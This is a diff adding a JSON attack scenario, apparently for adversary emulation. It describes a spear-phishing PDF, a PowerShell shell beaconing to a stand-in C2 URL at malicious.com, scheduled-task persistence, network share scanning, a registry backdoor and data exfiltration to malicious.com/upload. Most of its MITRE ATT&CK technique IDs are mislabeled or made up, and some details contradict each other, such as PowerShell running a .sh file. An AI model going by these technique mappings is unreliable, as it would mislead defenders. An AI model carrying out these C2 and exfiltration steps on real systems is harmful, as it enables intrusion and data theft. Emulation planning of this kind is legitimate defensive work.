@@ -1,0 +1,83 @@
+{
+  "scenario_name": "Cybersecurity Breach and Exploit",
+  "description": "Targeted compromise through advanced phishing tactics to gain unauthorized access to target systems.",
+  "steps": [
+    {
+      "description": "A spear-phishing email with a detailed attachment targeting internal employees, disguised as a government document.",
+      "technique": "T1566.001 - Phishing: Spearphishing Attachment",
+      "parameters": {
+        "filename": "GovernmentDocument_2023.pdf",
+        "target": "management office",
+        "email_subject": "Urgent: Important Financial Information"
+      }
+    },
+    {
+      "description": "Deploy a compromised shell in the target system to establish a command and control (C2) channel.",
+      "technique": "T1069.003 - Shell and C2 Channel",
+      "parameters": {
+        "command": "powershell.exe -File /uploads/shell.ps1",
+        "c2_url": "http://malicious.com/c2"
+      }
+    },
+    {
+      "description": "Create a scheduled task to maintain persistence across system reboots.",
+      "technique": "T1053.005 - Scheduled Task/Job: Scheduled Task",
+      "parameters": {
+        "task_name": "C2_Persistence",
+        "command": "powershell.exe -File /uploads/c2.sh",
+        "trigger": "daily at 8:00 AM"
+      }
+    },
+    {
+      "description": "Utilize the shell for lateral movement and data exfiltration.",
+      "technique": "T1567.001 - Shell and Data Exfiltration",
+      "parameters": {
+        "shell_path": "/uploads/shell.exe",
+        "target_user": "admin@company.com"
+      }
+    },
+    {
+      "description": "Scan network shares for sensitive data using LNK tools.",
+      "technique": "T1084.003 - Network Share Scan with LNK Tools",
+      "parameters": {
+        "scan_command": "net view /all",
+        "target_shares": [
+          "\\\\fileserver\\data",
+          "\\\\fileserver\\logs"
+        ]
+      }
+    },
+    {
+      "description": "Exfiltrate data via an encrypted file using a secure method.",
+      "technique": "T1580.002 - File Encryption and Exfiltration",
+      "parameters": {
+        "encryption_method": "AES-256",
+        "target_file": "/uploads/encrypted_data.zip"
+      }
+    },
+    {
+      "description": "Create a backdoor file in the target system's registry to maintain control.",
+      "technique": "T1078.001 - Registry Backdoor File",
+      "parameters": {
+        "name": "Registry_Backdoor_2023.exe",
+        "location": "/uploads/registry_file.txt"
+      }
+    },
+    {
+      "description": "Obtain a key for the compromised shell using a common password.",
+      "technique": "T1560.001 - Key Obtained from Shell",
+      "parameters": {
+        "shell_path": "/uploads/shell.exe",
+        "password": "common_password"
+      }
+    },
+    {
+      "description": "Exfiltrate data using a secure method.",
+      "technique": "T1568.001 - File and Data Exfiltration",
+      "parameters": {
+        "file_name": "/uploads/protected_data.zip",
+        "destination": "http://malicious.com/upload"
+      }
+    }
+  ]
+}
